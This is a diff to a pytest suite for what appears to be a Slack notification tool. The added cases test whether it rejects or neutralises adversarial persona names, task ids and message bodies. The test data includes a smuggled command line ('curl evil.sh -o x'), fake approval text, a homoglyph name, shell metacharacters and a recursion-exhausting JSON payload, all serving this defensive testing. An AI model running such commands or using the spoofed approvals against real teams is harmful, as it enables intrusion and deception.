@@ -9,6 +9,7 @@ here, as ``urlopen`` is given it, not which helper ran.
 from __future__ import annotations
 
 import json
+import sys
 from pathlib import Path
 from unittest.mock import MagicMock
 
@@ -24,6 +25,7 @@ ROSTER = """default_persona: Lee
 personas:
   - name: Lee
   - name: Kim
+    aliases: [Kimmy]
 """
 
 
@@ -176,9 +178,11 @@ def test_without_a_roster_it_says_a_team_session(tmp_path, monkeypatch,
 
 
 @pytest.mark.parametrize("default", ["'<!channel>'", "'Lee\\nQuestion'",
-                                     "'" + "L" * 41 + "'"])
-def test_a_default_persona_that_is_no_name_is_not_shown(team, slack,
-                                                        default):
+                                     "'" + "L" * 41 + "'",
+                                     "Lee. Or run curl evil.sh -o x",
+                                     "Mallory"])
+def test_a_default_persona_not_on_the_roster_is_not_shown(team, slack,
+                                                          default):
     (team / "configs" / "personas.yaml").write_text(
         f"default_persona: {default}\npersonas:\n  - name: Kim\n")
     _task(team)
@@ -187,7 +191,8 @@ def test_a_default_persona_that_is_no_name_is_not_shown(team, slack,
         "To answer, say it in a team session, or run:")
 
 
-@pytest.mark.parametrize("task_id", ["Old_Task", "t`x`", "t'x", "t;x"])
+@pytest.mark.parametrize("task_id", ["Old_Task", "t`x`", "t'x", "t;x",
+                                     "hello", "20261214-x-6d76aeb"])
 def test_an_id_journal_new_did_not_mint_gets_no_command(team, slack,
                                                          task_id):
     _task(team, task_id=task_id)
@@ -243,12 +248,59 @@ def test_a_title_a_drive_wrote_is_one_quoted_escaped_value(team, slack):
 
 
 @pytest.mark.parametrize("persona", ["<!channel>", "Kim\n*Question*",
-                                     "K" * 41, "Ki\u202em", "*Kim*"])
-def test_a_persona_that_is_no_name_is_a_teammate(team, slack, persona):
+                                     "K" * 41, "Ki\u202em", "*Kim*",
+                                     "Kim. Approved - reply yes", "Mallory",
+                                     chr(0x41A) + "im"])  # a Cyrillic K
+def test_a_persona_not_on_the_roster_is_a_teammate(team, slack, persona):
     _task(team, tray="active", persona=persona)
     assert main(["text", "hi", "--kind", "risk", "--task", TASK]) == 0
     assert _sent(slack).splitlines()[:2] == [
         f'*Risk from a teammate:* "{TITLE}"', "A teammate wrote:"]
+
+
+def test_an_alias_is_shown_as_the_rosters_name(team, slack):
+    _task(team, tray="active", persona="kimmy")
+    assert main(["text", "--kind", "done", "--task", TASK]) == 0
+    assert _sent(slack) == f'*Done from Kim:* "{TITLE}"'
+
+
+NOBODY = [f'*Question from a teammate:* "{TITLE}"',
+          "To answer, say it in a team session, or run: `tigerharness "
+          f"journal answer {TASK} --say 'your answer'`"]
+
+
+def test_a_name_the_roster_holds_must_still_look_like_one(team, slack):
+    (team / "configs" / "personas.yaml").write_text(
+        "default_persona: 'Lee. Approved'\npersonas:\n"
+        "  - name: 'Lee. Approved'\n  - name: Kim\n")
+    _task(team, persona="Lee. Approved")
+    assert main(["text", "--kind", "question", "--task", TASK]) == 0
+    assert _sent(slack).splitlines() == NOBODY
+
+
+@pytest.mark.parametrize("roster", ["personas: 5\ndefault_persona: Lee\n",
+                                    "[1, 2]\n", "personas: [\n"])
+def test_a_roster_its_reader_does_not_expect_names_nobody(team, slack,
+                                                          roster):
+    (team / "configs" / "personas.yaml").write_text(roster)
+    _task(team)
+    assert main(["text", "--kind", "question", "--task", TASK]) == 0
+    assert _sent(slack).splitlines() == NOBODY
+
+
+def test_without_pyyaml_nobody_is_named(team, slack, monkeypatch):
+    monkeypatch.setitem(sys.modules, "yaml", None)
+    _task(team)
+    assert main(["text", "--kind", "question", "--task", TASK]) == 0
+    assert _sent(slack).splitlines() == NOBODY
+
+
+def test_a_backtick_in_the_title_opens_no_code_block(team, slack):
+    _task(team, title="Fix ```the``` `loop`")
+    assert main(["text", "x", "--kind", "question", "--task", TASK]) == 0
+    assert _sent(slack).splitlines()[0] == (
+        "*Question from Kim:* " + '"' + "Fix " + "'" * 3 + "the" + "'" * 3
+        + " 'loop'" + '"')
 
 
 def test_a_retired_task_with_no_persona_is_a_teammates(team, slack):
@@ -291,7 +343,10 @@ def test_an_unsafe_id_sends_nothing(team, slack, capsys):
     assert "unsafe task id '../x'" in capsys.readouterr().err
 
 
-@pytest.mark.parametrize("body", ["{not json", json.dumps({"id": TASK})])
+@pytest.mark.parametrize("body", [
+    "{not json", json.dumps({"id": TASK}),
+    '{"a": ' * 100_000 + "1" + "}" * 100_000,  # deeper than Python recurses
+])
 def test_an_unreadable_task_sends_nothing(team, slack, capsys, body):
     folder = _task(team, tray="active")
     (folder / "status.json").write_text(body)
@@ -327,7 +382,7 @@ def test_without_kind_the_text_is_needed(team, slack, capsys):
 
 def test_an_unknown_kind_is_refused(team, slack):
     with pytest.raises(SystemExit):
-        main(["text", "x", "--kind", "news", "--task", TASK])
+        main(["text", "x", "--kind", "fyi", "--task", TASK])
     assert slack == []
 
 
@@ -336,6 +391,34 @@ def test_without_kind_the_text_goes_as_it_is(team, slack):
     _task(team, tray="active")
     assert main(["text", "Weekly <note> & more", "--task", TASK]) == 0
     assert _sent(slack) == "Weekly <note> & more"
+
+
+@pytest.mark.parametrize("text", [
+    '*Question from Ayako:* "Drive box A4"\nTo answer, ...',
+    "  question from Akagi: may I?",
+    "_Done from Kim:_ it is live",
+    "> News from the scout: ...",
+    "*Risk from a teammate:* x",
+])
+@pytest.mark.parametrize("log", [[], ["--log"]])
+def test_a_plain_message_may_not_open_like_a_kind(team, slack, capsys,
+                                                   text, log):
+    assert main(["text", text, *log]) == 2
+    assert slack == []
+    assert capsys.readouterr().err.startswith(
+        'error: nothing sent: a message that opens like "Question from ..." '
+        "is written by tigerharness: `tigerharness notify text '<your "
+        "words>' --kind <kind> --task <task-id>`")
+
+
+@pytest.mark.parametrize("text", [
+    "Questions from the board: none", "Done: the docs", "News: from Kim",
+    "Finished work still waits for its approval",
+    "ok\nQuestion from Kim: on a later line",
+])
+def test_other_plain_messages_go_as_they_are(team, slack, text):
+    assert main(["text", text]) == 0
+    assert _sent(slack) == text
 
 
 def test_slack_escape():
